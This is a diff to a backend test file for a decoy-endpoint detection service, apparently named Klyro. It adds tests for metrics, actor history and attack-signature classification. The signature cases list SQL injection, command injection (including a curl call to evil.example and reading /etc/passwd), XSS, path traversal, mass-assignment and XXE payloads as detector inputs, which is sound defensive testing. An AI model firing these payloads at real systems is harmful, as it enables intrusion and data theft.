@@ -939,6 +939,8 @@ with tempfile.TemporaryDirectory(prefix="klyro-backend-test-") as data_dir:
         assert status == 403, (status, payload)
         status, payload = request(base, "/api/v1")
         assert payload["decoys"]["list"] == "/api/v1/admin/decoys", payload
+        assert payload["decoys"]["metrics"] == "/api/v1/admin/endpoint-metrics", payload
+        assert payload["decoys"]["detectionContext"] == "/api/v1/admin/decoy-detections/:id/context", payload
         assert payload["decoyDelivery"] == "/api/v1/decoy-deliveries", payload
         assert payload["detections"] == "/api/v1/detections", payload
         assert payload["detect"] == "/api/v1/detect", payload
@@ -1627,6 +1629,69 @@ with tempfile.TemporaryDirectory(prefix="klyro-backend-test-") as data_dir:
         status, eps = request(base, f"/api/v1/admin/decoys/{endpoint_id}/detections?kind=test", token=tokens[0])
         assert eps["total"] == 1 and eps["items"][0]["kind"] == "test", eps
 
+        # Setup check: a reserved test User-Agent marks a test detection without admin auth.
+        status, body, _ = raw_request(base, "/api/v1/admin/users", "GET", headers={
+            **ep_base_headers, "User-Agent": "WebDecoy-Test/1.0 (setup check)",
+        })
+        assert status == 200 and json.loads(body) == {"status": "ok"}, (status, body)
+        status, body, _ = raw_request(base, "/api/v1/admin/users", "GET", headers={
+            **ep_base_headers, "User-Agent": "Klyro-Test/1.0",
+        })
+        assert status == 200, (status, body)
+        status, eps = request(base, f"/api/v1/admin/decoys/{endpoint_id}/detections?kind=test", token=tokens[0])
+        assert eps["total"] == 3, eps
+        assert any("WebDecoy-Test/1.0" in item["user_agent"] for item in eps["items"]), eps
+        assert any(item["user_agent"] == "Klyro-Test/1.0" for item in eps["items"]), eps
+        status, eps = request(base, f"/api/v1/admin/decoys/{endpoint_id}/detections?include_tests=false", token=tokens[0])
+        assert status == 200 and eps["total"] == 6 and all(item["kind"] != "test" for item in eps["items"]), eps
+        status, eps = request(base, f"/api/v1/admin/decoys/{endpoint_id}/detections?kind=test&include_tests=false", token=tokens[0])
+        assert status == 200 and eps["total"] == 3, eps
+        status, payload = request(base, "/api/v1/admin/decoy-detections?include_tests=maybe", token=tokens[0])
+        assert status == 400, (status, payload)
+
+        # Endpoint metrics: request volume, unique IPs, attack types, HTTP methods.
+        status, metrics = request(base, f"/api/v1/admin/endpoint-metrics?decoy_id={endpoint_id}&days=30", token=tokens[0])
+        assert status == 200, (status, metrics)
+        assert metrics["decoy_id"] == endpoint_id and metrics["source"] == "endpoint" and metrics["days"] == 30, metrics
+        assert metrics["request_volume"] == 6, metrics
+        assert metrics["unique_ips"] == 1, metrics
+        assert metrics["attacks_detected"] == 4, metrics
+        attacks_dist = {item["attack_type"]: item["count"] for item in metrics["attack_type_distribution"]}
+        assert attacks_dist == {"sql_injection": 3, "xss": 1, "mass_assignment": 1}, attacks_dist
+        method_dist = {item["method"]: item["count"] for item in metrics["http_method_usage"]}
+        assert method_dist == {"POST": 4, "PUT": 1, "GET": 1}, method_dist
+        assert sum(item["count"] for item in metrics["volume_by_day"]) == 6, metrics["volume_by_day"]
+        status, metrics_all = request(base, f"/api/v1/admin/endpoint-metrics?property_id={api_property_id}", token=tokens[0])
+        assert status == 200 and metrics_all["decoy_id"] is None and metrics_all["request_volume"] >= 6, metrics_all
+        for bad_query in ("days=0", "days=91", "days=x", "decoy_id=abc"):
+            status, payload = request(base, "/api/v1/admin/endpoint-metrics?" + bad_query, token=tokens[0])
+            assert status == 400, (bad_query, status, payload)
+        status, payload = request(base, "/api/v1/admin/endpoint-metrics?decoy_id=999999", token=tokens[0])
+        assert status == 404, (status, payload)
+        status, payload = request(base, "/api/v1/admin/endpoint-metrics")
+        assert status == 401, (status, payload)
+        status, payload = request(base, "/api/v1/admin/endpoint-metrics", token=tokens[1])
+        assert status == 403, (status, payload)
+
+        # Actor history groups non-test detections by keyed IP hash.
+        status, context = request(base, f"/api/v1/admin/decoy-detections/{sqli['id']}/context", token=tokens[0])
+        assert status == 200 and context["detection_id"] == sqli["id"] and context["ip_hash"] == sqli["ip_hash"], context
+        actor = context["actor"]
+        assert actor and actor["detections"] >= 6 and actor["first_seen_at"] and actor["last_seen_at"], context
+        assert all(item.get("kind") != "test" for item in actor["recent"]), actor["recent"]
+        assert len(actor["recent"]) <= 10, actor["recent"]
+        assert any(item["decoy_id"] == endpoint_id for item in actor["decoys"]), actor["decoys"]
+        actor_methods = {item["method"]: item["count"] for item in actor["methods"]}
+        assert actor_methods.get("GET", 0) >= 1 and actor_methods.get("POST", 0) >= 4, actor_methods
+        actor_attacks = {item["attack_type"] for item in actor["attack_type_distribution"]}
+        assert {"sql_injection", "xss"} <= actor_attacks, actor_attacks
+        status, payload = request(base, f"/api/v1/admin/decoy-detections/{sqli['id']}/context", token=tokens[1])
+        assert status == 403, (status, payload)
+        status, payload = request(base, "/api/v1/admin/decoy-detections/999999/context", token=tokens[0])
+        assert status == 404, (status, payload)
+        status, payload = request(base, "/api/v1/admin/decoy-detections/999999/context")
+        assert status == 401, (status, payload)
+
         # Endpoint with all methods, capture off, default poison response, Discovery tactic.
         status, poison_endpoint = request(base, "/api/v1/admin/decoys", "POST", {
             "name": "Debug Config Endpoint",
@@ -1682,6 +1747,64 @@ with tempfile.TemporaryDirectory(prefix="klyro-backend-test-") as data_dir:
         assert combo["mitre"]["tactic"]["id"] == "TA0009" and combo["mitre"]["tactic"]["name"] == "Collection", combo["mitre"]
         java = next(item for item in file_dets["items"] if item["attack_signatures"] == ["java_serialization"])
         assert java["attack_signature_score"] == 60 and java["unified_score"] == 80, java
+
+        # Extended signature patterns from the endpoint reference.
+        status, sig_endpoint = request(base, "/api/v1/admin/decoys", "POST", {
+            "name": "Signature Probe Endpoint",
+            "path": "/api/signatures",
+            "decoy_type": "endpoint",
+            "allowed_methods": ["POST"],
+            "capture_body": True,
+            "property_id": api_property_id,
+        }, tokens[0])
+        assert status == 201, (status, sig_endpoint)
+        sig_host = f"{sig_endpoint['short_code']}.d.klyro.test"
+        json_type = "application/json"
+        text_type = "text/plain"
+        xml_type = "application/xml"
+        sig_cases = [
+            ("admin'--", text_type, ["sql_injection"]),
+            ("WAITFOR DELAY '0:0:5'", text_type, ["sql_injection"]),
+            ("SLEEP(10)", text_type, ["sql_injection"]),
+            ("BENCHMARK(1000000,MD5(1))", text_type, ["sql_injection"]),
+            ("SELECT /* comment */ 1", text_type, ["sql_injection"]),
+            ("EXEC sp_executesql N'select 1'", text_type, ["sql_injection"]),
+            ("q=' AND '1'='1", text_type, ["sql_injection"]),
+            ("SELECT * FROM users", text_type, ["sql_injection"]),
+            ("DROP TABLE users", text_type, ["sql_injection"]),
+            ("1' UNION ALL SELECT password FROM users", text_type, ["sql_injection"]),
+            ("; ls -la", text_type, ["command_injection"]),
+            ("`whoami`", text_type, ["command_injection"]),
+            ("$(cat /etc/passwd)", text_type, ["command_injection", "path_traversal"]),
+            ("${7*7}", text_type, ["command_injection"]),
+            ("eval(base64_decode('x'))", text_type, ["command_injection"]),
+            ("; curl http://evil.example/x |", text_type, ["command_injection"]),
+            ("<img src=x onerror=alert(1)>", text_type, ["xss"]),
+            ("<svg onload=alert(1)>", text_type, ["xss"]),
+            ("<iframe src=//evil.example></iframe>", text_type, ["xss"]),
+            ("<div onclick=alert(1)>", text_type, ["xss"]),
+            ("<a href=data:text/html,<script>alert(1)</script>>", text_type, ["xss"]),
+            ("%2e%2e%5cwindows", text_type, ["path_traversal"]),
+            ("%252e%252e%252fetc", text_type, ["path_traversal"]),
+            ("..%c0%afetc", text_type, ["path_traversal"]),
+            ("/etc/shadow", text_type, ["path_traversal"]),
+            ("c:\\boot.ini", text_type, ["path_traversal"]),
+            ('{"isAdmin": true}', json_type, ["mass_assignment"]),
+            ('{"user_type": "administrator"}', json_type, ["mass_assignment"]),
+            ('{"access_level": 9, "privilege": "root"}', json_type, ["mass_assignment"]),
+            ('{"isAdmin": true}', text_type, []),
+            ('<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://evil.example/x">]><foo/>', xml_type, ["xxe"]),
+        ]
+        for body_text, content_type, _expected in sig_cases:
+            status, body, _ = raw_bytes_request(base, "/api/signatures", "POST", body_text, headers={
+                "Host": sig_host, "Content-Type": content_type, "User-Agent": "smoke-endpoint-scanner/1.0",
+            })
+            assert status == 200, (body_text, status, body[:120])
+        status, sig_dets = request(base, f"/api/v1/admin/decoys/{sig_endpoint['id']}/detections?page_size=200", token=tokens[0])
+        assert status == 200 and sig_dets["total"] == len(sig_cases), sig_dets
+        by_request = {(item["content_type"], item["metadata"]["request_body"]): item["attack_signatures"] for item in sig_dets["items"]}
+        for body_text, content_type, expected in sig_cases:
+            assert by_request.get((content_type, body_text)) == expected, (body_text, content_type, expected, by_request.get((content_type, body_text)))
 
         # Custom-domain endpoint: exact path, XML-only XXE rule, default capture on.
         status, xml_endpoint = request(base, "/api/v1/admin/decoys", "POST", {
@@ -1809,7 +1932,7 @@ with tempfile.TemporaryDirectory(prefix="klyro-backend-test-") as data_dir:
         assert not any(item["decoy_name"] == "Admin Backup Trap" for item in auto_items), "other property detections leaked"
         assert any(item["source"] == "endpoint" and "sql_injection" in item["attack_signatures"] for item in auto_items), auto_items[:1]
         status, with_tests = request(base, "/api/automation/v1/detections?limit=50&include_tests=true", token=automation_key)
-        assert status == 200 and len(with_tests["detections"]) == len(auto_items) + 1, (len(with_tests["detections"]), len(auto_items))
+        assert status == 200 and len(with_tests["detections"]) == len(auto_items) + 3, (len(with_tests["detections"]), len(auto_items))
         assert any(item["kind"] == "test" for item in with_tests["detections"]), "include_tests must add test visits"
         status, page_one = request(base, "/api/automation/v1/detections?limit=1", token=automation_key)
         assert status == 200 and len(page_one["detections"]) == 1 and page_one["has_more"] is True, page_one
